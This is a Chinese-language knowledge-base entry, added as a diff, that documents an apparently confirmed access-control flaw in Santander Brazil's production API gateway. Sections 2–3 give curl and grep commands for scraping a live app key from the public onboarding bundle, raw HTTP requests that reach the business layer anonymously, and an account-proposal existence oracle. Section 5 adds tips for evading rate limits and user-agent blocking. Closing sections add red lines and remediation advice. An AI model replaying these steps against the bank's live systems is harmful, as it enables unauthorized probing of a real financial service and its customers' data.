@@ -1,0 +1,101 @@
+# Santander esbapi /digital-account-sms-authentication/v1/step/identify —— per-key ACL 漏配 → 匿名直达业务层 + gaId 存在性差分 + 内网下游 URL 泄漏
+
+## 0. 来源与定性
+- 2026-11-14，task#32 / finding_id=1705，verdict=verified / status=confirmed
+- 执行位置：ARTEX 本机 Linux bash，python3 requests 直连 esbapi（UA okhttp/4.12.0，请求间隔 ≥5s）
+- 全程零账号 / 零 Cookie / 零 Authorization / 零 TLS 客户端证书
+- 严重度：medium（ACL 漏配 + 匿名存在性 oracle + 内网服务泄露；未取得 PII、未触发 OTP）
+- 与既有条目的关系：kb 1421 讲「auth SPA 的 4 个 key 各自穿透端点」的通用打法；kb 1726 / 1754 讲同一开户 SPA 的 /bff-mob-opening-current-account/v1 端点（CPF oracle 与 proposal/start 读写）。**本条是不同端点 + 不同 key 来源文件 + 不同 oracle**，不重复。
+
+## 1. 前置条件
+1. 目标开户 SPA 的生产 bundle 公网可读（本例 https://abrasuaconta.santander.com.br/onboarding/ 的 Angular chunk-LJBATGMS.js，key 明文在 urlConfig.zup_app_key）。
+2. key 随前端发版轮换，**每次现场重取，不要硬编码历史值**。
+3. 无需任何用户凭证；本机挂系统代理时必须 `--noproxy '*'`（requests 用 trust_env=False），否则代理页会造出假 200。
+4. 限速 ≥5s/请求；UA 用 okhttp/4.12.0（该网关的前端移动包 UA）或浏览器 UA。
+
+## 2. 取 key 与端点契约
+```bash
+curl -sk --noproxy '*' -A '<Chrome UA>' 'https://<OPEN_ACCOUNT_SPA>/onboarding/'   # 列 chunk-*.js
+curl -sk --noproxy '*' -A '<Chrome UA>' 'https://<SPA_HOST>/onboarding/chunk-<HASH>.js' -o c.js
+grep -oE '(zup_app_key|zupAppKey|gw-app-key|appKey)["'"'"']?[:=]["'"'"']?[0-9a-f]{32}' c.js
+grep -oE 'digital-account-sms-authentication[^"'"'"']{0,80}' c.js
+```
+- AppInterceptorService 对 `digital-account-sms-authentication` 注入 `gw-app-key=urlConfig.zup_app_key`
+- token 模块：`TokenHttpService.validateToken(gaId, token) → postStepAuth(STEP_ID.IDENTIFY)`
+- 实例 key（生产，取自公开 bundle）：`53014400827d0138e2<REDACTED>`（**已轮换风险，现场重取**）
+
+## 3. 复现步骤与判据（含阴性对照）
+
+### 3.1 阴性对照：证明网关是「按 key 查配置文件」
+```http
+POST /digital-account-sms-authentication/v1/step/identify  HTTP/1.1
+Host: esbapi.santander.com.br
+Content-Type: application/json
+
+{"gaId":"24032845","token":"123"}
+```
+- 不带 key → `HTTP 400 {"message":"GW Api key not sent in request"}`
+- 随机 32hex key（`?gw-app-key=00000000000000000000000000000000`）→ `HTTP 404 {"statusCode":404,"error":"Not Found","message":"GWAppKey file not found"}`
+- 现网其他 key（17379590… / a6964780… / 420de8d0… / 5be07cc0…）→ `HTTP 403 {"message":"Application key is not allowed to call this resource method"}`
+
+### 3.2 命中：per-key ACL 放行至 BFF 业务层
+```http
+POST /digital-account-sms-authentication/v1/step/identify?gw-app-key=53014400827d0138e2<REDACTED>  HTTP/1.1
+Host: esbapi.santander.com.br
+Content-Type: application/json;charset=UTF-8
+User-Agent: okhttp/4.12.0
+
+{"gaId":"24032845","token":"123"}
+```
+```http
+HTTP 401
+{"statusCode":401,"error":"Unauthorized","message":"Bad Credentials",
+ "attributes":{"errorCode":2003,"title":"STEP_TOKEN_EXPIRED"}}
+```
+判据：返回的是 **BFF 业务错误对象**（`errorCode/title`），不是网关统一的 JWT/鉴权壳 ⇒ 请求已穿过网关到达业务层。
+方法级对照：同一 key 发 `GET` 同一路径 → `HTTP 403 {"message":"Application key is not allowed to call this resource method"}` ⇒ ACL 精确到方法级，**只有 POST 被漏配**。
+
+### 3.3 证明进入 Bean Validation
+- `{}` → `HTTP 400 {"errorCode":9003,"title":"MISSING_REQUEST_PARAMETER",...}`
+- `{"gaId":"abc","token":"123"}` → `HTTP 400` 类型转换错误
+⇒ 字段为 `gaId`、`token`，请求确实进入业务参数校验。
+
+### 3.4 gaId 存在性差分 + 内网下游 URL 泄漏
+```http
+POST /digital-account-sms-authentication/v1/step/identify?gw-app-key=<同 key>  HTTP/1.1
+Content-Type: application/json
+
+{"gaId":"00000000","token":"ABC"}
+```
+```json
+{"errorCode":9999,"title":"UNKNOWN_ERROR","details":"...(GET https://mob-onbpf.paas.santanderbr.corp/opf-system-db/v1/proposals:search?type=PROPOSAL_ID&value=0)..."}
+```
+- 不存在的 gaId → `errorCode 9999`，details 明文拼出下游完整调用 URL（`OpfClient#search`，下游 HTTP 500；`value` 为去前导零后的 gaId）
+- 存在的 gaId → 回到 3.2 的 `errorCode 2003 STEP_TOKEN_EXPIRED`
+⇒ 两档回显可区分 = **匿名 gaId 存在性 oracle**；异常分支还泄漏内网服务名 `mob-onbpf.paas.santanderbr.corp` 与 API 路径 `/opf-system-db/v1/proposals:search`。
+
+## 4. 判据速查
+| 响应 | 含义 |
+|---|---|
+| 400 `GW Api key not sent` / 404 `GWAppKey file not found` | key 没带 / key 已轮换 |
+| 403 `Application key is not allowed to call this resource method` | key 存在但未被授权该方法（方法级 ACL 生效） |
+| 401/400 且 body 是 `{errorCode,title}` 业务对象 | **命中**：per-key ACL 漏配，匿名直达业务层 |
+| 200 + 业务数据 | 更严重：连用户会话校验都缺 |
+| 连接 000 / 代理页 200 | 没加 `--noproxy '*'`，或出口被风控 |
+
+## 5. 失败时的常见原因
+1. key 过期：前端一发版就换，必须从当前 bundle 重取（`urlConfig.zup_app_key`）。
+2. 方法用错：GET 恒 403，别拿 GET 的 403 当成「端点不存在」。
+3. 走系统代理/代理池拿到伪造的 200/假 body —— 本类第一误报源。
+4. 出口 UA 被边缘策略拦：换 okhttp/4.12.0 或浏览器 UA。
+5. 请求过快被限流：间隔 ≥5s。
+
+## 6. 影响与边界
+- 影响：网关 Application Key 鉴权退化为「key 持有即可调用」，且该 BFF 端点自身不校验用户会话；匿名方可探测开户提案（gaId）是否存在，并拿到内网下游服务基址与 API 路径，为后续伪造/滥用 OTP 校验链提供入口。
+- 边界：本轮未取得手机号/邮箱等 PII，未调用 `proposal/start`、未投递 OTP，故定 medium。
+- 红线：不要对真实客户 gaId/手机号批量探测或触发短信；不要尝试猜 OTP。
+
+## 7. 修复建议
+- 网关 per-key ACL 应与方法/资源矩阵自动对齐，避免单方法漏配；业务端点必须有用户级会话/风控校验（不接受「key 即身份」）。
+- 错误 details 不得回显下游完整 URL/内网主机名（统一 5xx 文案 + traceId）。
+- 生产 app key 不得打包进公网静态资源；改用短期、绑定来源（mTLS/IP 白名单/DPoP）的凭证。
